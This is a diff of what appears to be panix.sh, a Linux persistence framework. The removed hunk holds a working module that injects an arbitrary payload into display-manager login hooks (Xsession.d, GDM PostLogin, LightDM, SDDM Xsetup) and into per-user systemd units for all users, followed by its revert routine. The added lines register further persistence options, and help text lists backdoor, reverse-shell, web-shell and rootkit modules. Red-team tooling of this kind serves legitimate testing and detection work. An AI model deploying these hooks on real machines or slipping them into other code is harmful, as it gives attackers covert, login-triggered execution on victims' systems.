-		ln -sf "$unit_file" "${wants_dir}/${unit_name}" 2>/dev/null
-		echo "[+] Enabled unit via symlink: ${wants_dir}/${unit_name}"
-
-		# Fix ownership when running as root for non-root users
-		if check_root && [[ "$home_dir" != "/root" ]]; then
-			local owner
-			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
-			if [[ -n "$owner" ]]; then
-				chown -R "$owner" "${home_dir}/.config/systemd"
-				chown "$owner" "$script_path"
-				chown "$owner" "$(dirname "$script_path")"
-			fi
-		fi
-
-		deployed=1
-	}
-
-	if check_root; then
-		echo "[*] Running as root — deploying to all detected display manager hooks."
-		echo ""
-
-		# ============================================================
-		# Hook 1: /etc/X11/Xsession.d/ drop-in (Debian/Ubuntu/derivatives)
-		# ============================================================
-		# The Xsession script sources all files in /etc/X11/Xsession.d/
-		# in alphabetical order during graphical login. Files are sourced
-		# (with "."), not executed — no shebang needed.
-		# This is used by GDM, LightDM, and SDDM on Debian-based systems.
-
-		if [[ -d /etc/X11/Xsession.d ]]; then
-			local xsession_script="/etc/X11/Xsession.d/99panix"
-			printf '# PANIX — X session persistence hook\n%s\n' "$payload" > "$xsession_script"
-			chmod 0644 "$xsession_script"
-			echo "[+] Created Xsession.d drop-in: $xsession_script"
-			deployed=1
-		fi
-
-		# ============================================================
-		# Hook 2: GDM PostLogin script
-		# ============================================================
-		# GDM runs executable scripts in its PostLogin directory after
-		# successful authentication. The "Default" script runs for all
-		# users. Works with both X11 and Wayland sessions.
-		#   Debian/Ubuntu: /etc/gdm3/PostLogin/
-		#   RHEL/Fedora:   /etc/gdm/PostLogin/
-
-		local gdm_postlogin_dir=""
-		if [[ -d /etc/gdm3/PostLogin ]]; then
-			gdm_postlogin_dir="/etc/gdm3/PostLogin"
-		elif [[ -d /etc/gdm/PostLogin ]]; then
-			gdm_postlogin_dir="/etc/gdm/PostLogin"
-		elif [[ -d /etc/gdm3 ]]; then
-			mkdir -p /etc/gdm3/PostLogin
-			gdm_postlogin_dir="/etc/gdm3/PostLogin"
-		elif [[ -d /etc/gdm ]]; then
-			mkdir -p /etc/gdm/PostLogin
-			gdm_postlogin_dir="/etc/gdm/PostLogin"
-		fi
-
-		if [[ -n "$gdm_postlogin_dir" ]]; then
-			local gdm_script="${gdm_postlogin_dir}/Default"
-
-			if [[ -f "$gdm_script" ]] && ! grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
-				# Existing Default script — backup and inject
-				cp "$gdm_script" "${gdm_script}.bak"
-				printf '\n# PANIX\n%s\n' "$payload" >> "$gdm_script"
-				echo "[+] Injected into existing GDM PostLogin script: $gdm_script"
-			elif [[ -f "$gdm_script" ]] && grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
-				echo "[*] GDM PostLogin already contains PANIX payload, skipping."
-			else
-				# Create new Default script
-				printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$gdm_script"
-				chmod +x "$gdm_script"
-				echo "[+] Created GDM PostLogin script: $gdm_script"
-			fi
-			deployed=1
-		fi
-
-		# ============================================================
-		# Hook 3: LightDM session-setup-script
-		# ============================================================
-		# LightDM's session-setup-script directive runs a script as root
-		# before the user session starts. We use a drop-in config in
-		# /etc/lightdm/lightdm.conf.d/ to avoid modifying the main config.
-
-		if [[ -d /etc/lightdm ]]; then
-			local lightdm_conf_dir="/etc/lightdm/lightdm.conf.d"
-			local lightdm_script="/usr/local/bin/panix-graphical-session.sh"
-
-			mkdir -p "$lightdm_conf_dir"
-
-			# Create the payload script
-			printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$lightdm_script"
-			chmod +x "$lightdm_script"
-
-			# Create the drop-in config pointing to our script
-			printf '# PANIX\n[Seat:*]\nsession-setup-script=%s\n' "$lightdm_script" > "${lightdm_conf_dir}/99-panix.conf"
-
-			echo "[+] Created LightDM session-setup-script: $lightdm_script"
-			echo "[+] Created LightDM drop-in config: ${lightdm_conf_dir}/99-panix.conf"
-			deployed=1
-		fi
-
-		# ============================================================
-		# Hook 4: SDDM Xsetup script
-		# ============================================================
-		# SDDM (KDE's display manager) runs /usr/share/sddm/scripts/Xsetup
-		# before the X server session starts. We inject into it if found.
-
-		local sddm_xsetup="/usr/share/sddm/scripts/Xsetup"
-		if [[ -f "$sddm_xsetup" ]]; then
-			if ! grep -q "# PANIX" "$sddm_xsetup" 2>/dev/null; then
-				cp "$sddm_xsetup" "${sddm_xsetup}.bak"
-				printf '\n# PANIX\n%s\n' "$payload" >> "$sddm_xsetup"
-				echo "[+] Injected into SDDM Xsetup: $sddm_xsetup"
-			else
-				echo "[*] SDDM Xsetup already contains PANIX payload, skipping."
-			fi
-			deployed=1
-		fi
-
-		# ============================================================
-		# Hook 5: Deploy user-level hooks for all users
-		# ============================================================
-
-		echo ""
-		if [[ $wayland_default -eq 1 ]]; then
-			echo "[*] Deploying Wayland-compatible user-level hooks (systemd user unit)..."
-			for user_home in /home/*; do
-				if [[ -d "$user_home" ]]; then
-					deploy_wayland_user_unit "$user_home"
-				fi
-			done
-		elif [[ ${#user_hook_targets[@]} -gt 0 ]]; then
-			echo "[*] Deploying X11 user-level hooks (${user_hook_targets[*]})..."
-			for user_home in /home/*; do
-				if [[ -d "$user_home" ]]; then
-					deploy_user_hooks "$user_home"
-				fi
-			done
-		fi
-
-	else
-		# ============================================================
-		# Non-root: deploy to user-level hooks
-		# ============================================================
-
-		if [[ $wayland_default -eq 1 ]]; then
-			echo "[*] Running as non-root (Wayland) — deploying systemd user unit."
-			echo ""
-			deploy_wayland_user_unit "$HOME"
-		elif [[ ${#user_hook_targets[@]} -gt 0 ]]; then
-			echo "[*] Running as non-root (X11) — deploying to user-level hooks."
-			echo ""
-			deploy_user_hooks "$HOME"
-		else
-			echo "[-] No user-level session hooks detected on this system."
-			echo "    Neither Wayland nor X11 hooks could be determined."
-			echo "    Consider using --xdg (XDG autostart) or --dbus --session instead."
-			exit 1
-		fi
-	fi
-
-	# ================================================================
-	# Summary
-	# ================================================================
-
-	echo ""
-	if [[ $deployed -eq 0 ]]; then
-		echo "[-] Warning: No display manager hooks were found or deployed."
-		echo "    Ensure a graphical desktop environment is installed."
-	else
-		echo "[+] X session persistence established!"
-		echo "[*] Persistence triggers on the next graphical login."
-		if check_root; then
-			echo "[*] System-wide hooks (GDM PostLogin, Xsession.d) fire for ALL users."
-		fi
-		if [[ $wayland_default -eq 1 ]]; then
-			echo "[*] Wayland session — using systemd user unit (graphical-session.target)."
-		fi
-	fi
-}
-
-# Revert Module: revert_xsession.sh
-revert_graphical_session() {
-	usage_revert_graphical_session() {
-		echo "Usage: ./panix.sh --revert graphical-session"
-		echo "Reverts any changes made by the setup_graphical_session module."
-	}
-
-	local found=0
-
-	# ================================================================
-	# Helper: revert a single user-level session hook file
-	# ================================================================
-
-	revert_user_hook() {
-		local target="$1"
-
-		if [[ -f "$target" ]] && grep -q "# PANIX" "$target" 2>/dev/null; then
-			if [[ -f "${target}.bak" ]]; then
-				# Restore from backup
-				mv "${target}.bak" "$target"
-				echo "[+] Restored from backup: $target"
-			else
-				# Remove the PANIX marker and the line after it (the payload)
-				sed -i '/# PANIX/{N;d;}' "$target"
-
-				# Remove any empty trailing lines
-				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$target" 2>/dev/null
-
-				# If file is now empty, remove it
-				if [[ ! -s "$target" ]]; then
-					rm -f "$target"
-					echo "[+] Removed empty file: $target"
-				else
-					echo "[+] Removed PANIX lines from: $target"
-				fi
-			fi
-			found=1
-		fi
-	}
-
-	# ================================================================
-	# Helper: revert Wayland systemd user unit for a single user
-	# ================================================================
-
-	revert_wayland_user_unit() {
-		local home_dir="$1"
-		local unit_dir="${home_dir}/.config/systemd/user"
-		local wants_dir="${unit_dir}/graphical-session.target.wants"
-		local unit_file="${unit_dir}/panix-graphical-session.service"
-		local script_path="${home_dir}/.local/bin/panix-graphical-session.sh"
-
-		# Remove the WantedBy symlink
-		if [[ -L "${wants_dir}/panix-graphical-session.service" ]]; then
-			rm -f "${wants_dir}/panix-graphical-session.service"
-			echo "[+] Removed symlink: ${wants_dir}/panix-graphical-session.service"
-			found=1
-		fi
-
-		# Remove the unit file
-		if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
-			rm -f "$unit_file"
-			echo "[+] Removed systemd user unit: $unit_file"
-			found=1
-		fi
-
-		# Remove the payload script
-		if [[ -f "$script_path" ]] && grep -q "# PANIX" "$script_path" 2>/dev/null; then
-			rm -f "$script_path"
-			echo "[+] Removed payload script: $script_path"
-			found=1
-
-			# Clean up empty .local/bin/ directory
-			if [[ -d "$(dirname "$script_path")" ]] && [[ -z "$(ls -A "$(dirname "$script_path")" 2>/dev/null)" ]]; then
-				rmdir "$(dirname "$script_path")" 2>/dev/null
-			fi
-		fi
-
-		# Clean up empty wants directory
-		if [[ -d "$wants_dir" ]] && [[ -z "$(ls -A "$wants_dir" 2>/dev/null)" ]]; then
-			rmdir "$wants_dir" 2>/dev/null
-		fi
-	}
-
-	# Helper: revert all user-level hooks for a single user
-	revert_user_all() {
-		local home_dir="$1"
-		# X11 hooks
-		revert_user_hook "${home_dir}/.xprofile"
-		revert_user_hook "${home_dir}/.xsessionrc"
-		# Wayland hook
-		revert_wayland_user_unit "$home_dir"
-	}
-
-	# ================================================================
-	# Step 1: Remove /etc/X11/Xsession.d/ drop-in
-	# ================================================================
-
-	if [[ -f /etc/X11/Xsession.d/99panix ]]; then
-		rm -f /etc/X11/Xsession.d/99panix
-		echo "[+] Removed Xsession.d drop-in: /etc/X11/Xsession.d/99panix"
-		found=1
-	fi
-
-	# ================================================================
-	# Step 2: Revert GDM PostLogin script
-	# ================================================================
-
-	local gdm_postlogin_dirs=(
-		"/etc/gdm3/PostLogin"
-		"/etc/gdm/PostLogin"
-	)
-
-	for gdm_dir in "${gdm_postlogin_dirs[@]}"; do
-		local gdm_script="${gdm_dir}/Default"
-		if [[ -f "$gdm_script" ]] && grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
-			if [[ -f "${gdm_script}.bak" ]]; then
-				# Restore from backup (we injected into an existing script)
-				mv "${gdm_script}.bak" "$gdm_script"
-				echo "[+] Restored GDM PostLogin from backup: $gdm_script"
-			else
-				# We created this script — remove it entirely
-				rm -f "$gdm_script"
-				echo "[+] Removed GDM PostLogin script: $gdm_script"
-			fi
-			found=1
-		fi
-	done
-
-	# ================================================================
-	# Step 3: Remove LightDM drop-in config and script
-	# ================================================================
-
-	local lightdm_conf="/etc/lightdm/lightdm.conf.d/99-panix.conf"
-	local lightdm_script="/usr/local/bin/panix-graphical-session.sh"
-
-	if [[ -f "$lightdm_conf" ]] && grep -q "# PANIX" "$lightdm_conf" 2>/dev/null; then
-		rm -f "$lightdm_conf"
-		echo "[+] Removed LightDM drop-in config: $lightdm_conf"
-		found=1
-	fi
-
-	if [[ -f "$lightdm_script" ]] && grep -q "# PANIX" "$lightdm_script" 2>/dev/null; then
-		rm -f "$lightdm_script"
-		echo "[+] Removed LightDM session-setup-script: $lightdm_script"
-		found=1
-	fi
-
-	# ================================================================
-	# Step 4: Revert SDDM Xsetup script
-	# ================================================================
-
-	local sddm_xsetup="/usr/share/sddm/scripts/Xsetup"
-	if [[ -f "$sddm_xsetup" ]] && grep -q "# PANIX" "$sddm_xsetup" 2>/dev/null; then
-		if [[ -f "${sddm_xsetup}.bak" ]]; then
-			mv "${sddm_xsetup}.bak" "$sddm_xsetup"
-			echo "[+] Restored SDDM Xsetup from backup: $sddm_xsetup"
-		else
-			sed -i '/# PANIX/{N;d;}' "$sddm_xsetup"
-			echo "[+] Removed PANIX lines from SDDM Xsetup: $sddm_xsetup"
-		fi
-		found=1
-	fi
-
-	# ================================================================
-	# Step 5: Revert user-level hooks for all users
-	# ================================================================
-	# We always check X11 hooks (.xprofile, .xsessionrc) AND the
-	# Wayland systemd user unit, regardless of current session type,
-	# because the system may have changed since the artifacts were deployed.
-
-	if check_root; then
-		for user_home in /home/*; do
-			if [[ -d "$user_home" ]]; then
-				revert_user_all "$user_home"
-			fi
-		done
-		# Also check root's home
-		revert_user_all "/root"
-	else
-		revert_user_all "$HOME"
-	fi
-
-	# ================================================================
-	# Summary
-	# ================================================================
-
-	if [[ $found -eq 0 ]]; then
-		echo "[-] No PANIX X session persistence artifacts found."
-	else
-		echo "[+] X session persistence reverted."
-	fi
-
-	return 0
-}
-
 display_mitre_matrix() {
 	echo -e "\n\033[1;34mMITRE ATT&CK Matrix - Persistence Techniques Supported by PANIX\033[0m\n"
 	printf "%-25s %-40s %-15s %-40s %-20s %-70s\n" "Persistence Method" "Technique Name" "Technique ID" "Sub-technique Name" "Sub-technique ID" "URL"
@@ -27342,6 +31831,7 @@ display_mitre_matrix() {
 	printf "%-25s %-40s %-15s %-40s %-20s %-70s\n" \
 		"--at" "Scheduled Task" "T1053" "At" "T1053.002" "https://attack.mitre.org/techniques/T1053/002" \
 		"--acpi" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--adduser-hook" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--audit" "Event Triggered Execution" "T1546" "Audit Daemon Plugin" "T1546" "https://attack.mitre.org/techniques/T1546" \
 		"--authorized-keys" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
 		"--backdoor-user" "Create Account" "T1136" "Local Account" "T1136.001" "https://attack.mitre.org/techniques/T1136/001" \
@@ -27361,8 +31851,10 @@ display_mitre_matrix() {
 		"--dhcp" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--dpkg-hooks" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
 		"--ebpf" "Traffic Signaling" "T1205" "Port Knocking" "T1205.001" "https://attack.mitre.org/techniques/T1205/001" \
+		"--fail2ban" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--fstab" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--generator" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
+		"--gdb" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--git" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--graphical-session" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--grub" "Pre-OS Boot" "T1542" "N/A" "N/A" "https://attack.mitre.org/techniques/T1542" \
@@ -27371,6 +31863,7 @@ display_mitre_matrix() {
 		"--initd" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--inputrc" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--initramfs" "Pre-OS Boot" "T1542" "N/A" "N/A" "https://attack.mitre.org/techniques/T1542" \
+		"--inetd" "Create or Modify System Process" "T1543" "N/A" "N/A" "https://attack.mitre.org/techniques/T1543" \
 		"--kernel-hook" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--ld-audit" "Hijack Execution Flow" "T1574" "Dynamic Linker Hijacking" "T1574.006" "https://attack.mitre.org/techniques/T1574/006" \
 		"--ld-preload" "Hijack Execution Flow" "T1574" "Dynamic Linker Hijacking" "T1574.006" "https://attack.mitre.org/techniques/T1574/006" \
@@ -27378,6 +31871,7 @@ display_mitre_matrix() {
 		"--lkm" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
 		"--logrotate" "Scheduled Task/Job" "T1053" "N/A" "N/A" "https://attack.mitre.org/techniques/T1053" \
 		"--malicious-container" "Escape to Host" "T1610" "N/A" "N/A" "https://attack.mitre.org/techniques/T1610" \
+		"--mail" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--modprobe" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
 		"--modprobe-sysctl" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
 		"--malicious-package" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
@@ -27396,9 +31890,12 @@ display_mitre_matrix() {
 		"--rootkit" "Rootkit" "T1014" "N/A" "N/A" "https://attack.mitre.org/techniques/T1014" \
 		"--rsyslog" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--shadow-suid" "Abuse Elevation Control Mechanism" "T1548" "Setuid and Setgid" "T1548.001" "https://attack.mitre.org/techniques/T1548/001" \
+		"--share" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--shell-profile" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
 		"--skel" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
+		"--snmp" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--ssh-key" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
+		"--ssh-config" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--sshd-opts" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
 		"--sshrc" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--sudo-plugin" "Abuse Elevation Control Mechanism" "T1548" "Sudo and Sudo Caching" "T1548.003" "https://attack.mitre.org/techniques/T1548/003" \
@@ -27412,6 +31909,7 @@ display_mitre_matrix() {
 		"--systemd-shutdown" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--systemd-socket" "Traffic Signaling" "T1205" "Socket Filters" "T1205.002" "https://attack.mitre.org/techniques/T1205/002" \
 		"--tcp-wrappers" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--tmux" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--tmpfiles" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--udev" "Event Triggered Execution" "T1546" "Udev Rules" "T1546.017" "https://attack.mitre.org/techniques/T1546/017" \
 		"--user-env-generator" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
@@ -27506,6 +32004,11 @@ main() {
 				setup_acpi "$@"
 				exit
 				;;
+			--adduser-hook )
+				shift
+				setup_adduser_hook "$@"
+				exit
+				;;
 			--authorized-keys )
 				shift
 				setup_authorized_keys "$@"
@@ -27576,6 +32079,11 @@ main() {
 				setup_ebpf "$@"
 				exit
 				;;
+		--fail2ban )
+			shift
+			setup_fail2ban "$@"
+			exit
+			;;
 			--fstab )
 				shift
 				setup_fstab "$@"
@@ -27589,6 +32097,11 @@ main() {
 			--git )
 				shift
 				setup_git_persistence "$@"
+				exit
+				;;
+			--gdb )
+				shift
+				setup_gdb "$@"
 				exit
 				;;
 			--graphical-session )
@@ -27629,6 +32142,11 @@ main() {
 			--initramfs )
 				shift
 				setup_initramfs "$@"
+				exit
+				;;
+			--inetd )
+				shift
+				setup_inetd "$@"
 				exit
 				;;
 			--ld-audit )
@@ -27674,6 +32192,11 @@ main() {
 			--malicious-package )
 				shift
 				setup_malicious_package "$@"
+				exit
+				;;
+			--mail )
+				shift
+				setup_mail "$@"
 				exit
 				;;
 			--motd )
@@ -27756,14 +32279,29 @@ main() {
 				setup_skel "$@"
 				exit
 				;;
+			--snmp )
+				shift
+				setup_snmp "$@"
+				exit
+				;;
 			--shadow-suid )
 				shift
 				setup_shadow_suid "$@"
 				exit
 				;;
+			--share )
+				shift
+				setup_share "$@"
+				exit
+				;;
 			--ssh-key )
 				shift
 				setup_ssh_key "$@"
+				exit
+				;;
+			--ssh-config )
+				shift
+				setup_ssh_config "$@"
 				exit
 				;;
 			--sshd-opts )
@@ -27831,6 +32369,11 @@ main() {
 			setup_tcp_wrappers "$@"
 			exit
 			;;
+		--tmux )
+			shift
+			setup_tmux "$@"
+			exit
+			;;
 		--tmpfiles )
 				shift
 				setup_tmpfiles "$@"
@@ -27870,7 +32413,7 @@ main() {
 					echo "Example 2: ./panix.sh --revert all"
 					echo "Example 3: ./panix.sh --revert-all"
 					echo ""
-					echo "Modules: all, acpi, alternatives, at, audit, auto-completion, authorized-keys, backdoor-user, bash-completion, bash-env, bind-shell, ca-cert, cap, core-pattern, create-user, cron, cups, dbus, dhcp, dpkg-hooks, ebpf, fstab, malicious-container, generator, git, hwcaps, ifupdown, initd, inputrc, kernel-hook, ld-audit, ld-preload, less, lkm, logrotate, malicious-package, modprobe, modprobe-sysctl, motd, needrestart, nss, package-manager, pam, passwd-user, password-change, polkit, python-pth, rc-local, rootkit, rsyslog, shadow-suid, shell-profile, skel, ssh-key, sshd-opts, sshrc, sudo-plugin, sudoers, suid, system-binary, system-sleep, systemd, systemd-dropin, systemd-path, systemd-shutdown, systemd-socket, tcp-wrappers, tmpfiles, udev, user-env-generator, vim-plugin, xdg, graphical-session"
+					echo "Modules: all, acpi, adduser-hook, alternatives, at, audit, auto-completion, authorized-keys, backdoor-system-user, backdoor-user, bash-completion, bash-env, bind-shell, ca-cert, cap, core-pattern, create-user, cron, cups, dbus, dhcp, dpkg-hooks, ebpf, fail2ban, fstab, generator, gdb, git, graphical-session, grub, hwcaps, ifupdown, initd, initramfs, inputrc, inetd, kernel-hook, ld-audit, ld-preload, less, lkm, logrotate, mail, malicious-container, malicious-package, modprobe, modprobe-sysctl, motd, needrestart, network-manager, nss, package-manager, pam, passwd-user, password-change, polkit, python-pth, rc-local, reverse-shell, rootkit, rsyslog, shadow-suid, share, shell-profile, skel, snmp, ssh-config, ssh-key, sshd-opts, sshrc, sudo-plugin, sudoers, suid, system-binary, system-sleep, systemd, systemd-dropin, systemd-path, systemd-shutdown, systemd-socket, tcp-wrappers, tmux, tmpfiles, udev, user-env-generator, vim-plugin, web-shell, xdg"
 					echo ""
 					exit 1
 				fi
